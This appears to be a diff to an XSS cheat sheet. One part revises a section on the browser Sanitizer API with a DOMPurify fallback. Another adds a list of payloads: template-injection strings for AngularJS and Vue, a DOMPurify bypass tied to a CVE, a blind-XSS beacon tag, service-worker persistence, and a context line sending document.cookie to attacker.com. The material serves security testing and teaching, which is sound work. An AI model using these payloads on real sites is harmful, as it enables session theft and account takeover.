@@ -560,47 +560,15 @@ javascript:fetch('https://attacker.com/'+document.cookie)
 
 ### Sanitizer API (Native Browser Protection)
 
-The **Sanitizer API** provides built-in, native HTML sanitization in modern browsers (Chrome/Edge 105+, Safari experimental):
+`element.setHTML(html)` always drops scripts and event handlers, whatever it is told to allow. `setHTMLUnsafe` and old polyfills don't.
 
 ```javascript
-// Create a sanitizer instance
-const sanitizer = new Sanitizer();
-
-// Safe HTML insertion
-element.setHTML(userInput, { sanitizer });
-
-// Configure allowed elements and attributes
-const customSanitizer = new Sanitizer({
-  allowElements: ["b", "i", "em", "strong", "p"],
-  allowAttributes: {
-    class: ["p", "em"],
-  },
-  blockElements: ["script", "style"],
-});
-
-// Use custom sanitizer
-element.setHTML(untrustedHTML, { sanitizer: customSanitizer });
-
-// Get sanitized string (doesn't set DOM)
-const clean = sanitizer.sanitize(dirtyHTML);
+const only = new Sanitizer({ elements: ["b", "i", "em", "strong", "p"], attributes: ["class"] });
+if (Element.prototype.setHTML) element.setHTML(userInput, { sanitizer: only });
+else element.innerHTML = DOMPurify.sanitize(userInput); // browsers without it
 ```
 
-**Browser Support (2025):**
-
-- ✅ Chrome/Edge 105+
-- ✅ Firefox 117+ (behind flag)
-- ⚠️ Safari 17+ (experimental)
-
-**Fallback for older browsers:**
-
-```javascript
-if (Element.prototype.setHTML) {
-  element.setHTML(userInput, { sanitizer: new Sanitizer() });
-} else {
-  // Fallback to DOMPurify
-  element.innerHTML = DOMPurify.sanitize(userInput);
-}
-```
+An earlier draft had `allowElements`, `blockElements` and `sanitizer.sanitize()`: code written for it does not work today.
 
 ### Trusted Types
 
@@ -880,3 +848,12 @@ sequenceDiagram
     Note over Admin: Script executes in admin's browser
     Admin->>A: Callback to attacker server
 ```
+
+## Also: Angular and Vue, DOMPurify, blind, Swagger, service workers
+- AngularJS (ng-app): {{constructor.constructor('alert(1)')()}} or {{$on.constructor('alert(1)')()}}, works with < and > encoded. Vue 2 the first one; Vue 3 {{_openBlock.constructor('alert(1)')()}}. If {{7*7}} stays
+  as it is, no template is compiled there.
+- DOMPurify.version below 2.5.0 or 3.1.3: CVE-2024-47875. Clean output put into noscript, xmp, style or iframe by innerHTML is read a second time.
+- Blind, and CSP stops scripts: <img src=//YOURS referrerpolicy="unsafe-url"> tells you the full address of the page where it shows.
+- Input behind a call to an unknown name: alert(1));function x(){}// declares it, so the line runs.
+- Swagger UI: ?url= and ?configUrl= load your description on the site's origin; claim script only when it ran.
+- A same-origin callback answer can be registered as a service worker and stays after the fix.
